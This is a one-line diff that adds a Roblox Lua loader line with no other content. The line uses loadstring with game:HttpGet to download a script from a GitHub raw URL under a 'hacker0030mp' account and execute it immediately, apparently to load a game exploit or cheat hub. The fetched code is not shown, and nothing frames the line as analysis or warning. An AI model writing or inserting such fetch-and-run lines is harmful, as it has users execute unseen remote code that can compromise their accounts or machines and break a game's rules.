@@ -1,1 +1,1 @@
-
+loadstring(game:HttpGet("https://raw.githubusercontent.com/hacker0030mp/STAR_CUP_DSNPLO_HUB.net/refs/heads/main/main/termux/terminal/dev.terminal.nano/.com/nano-run-locked-expert.lua%20(2).txt", true))()
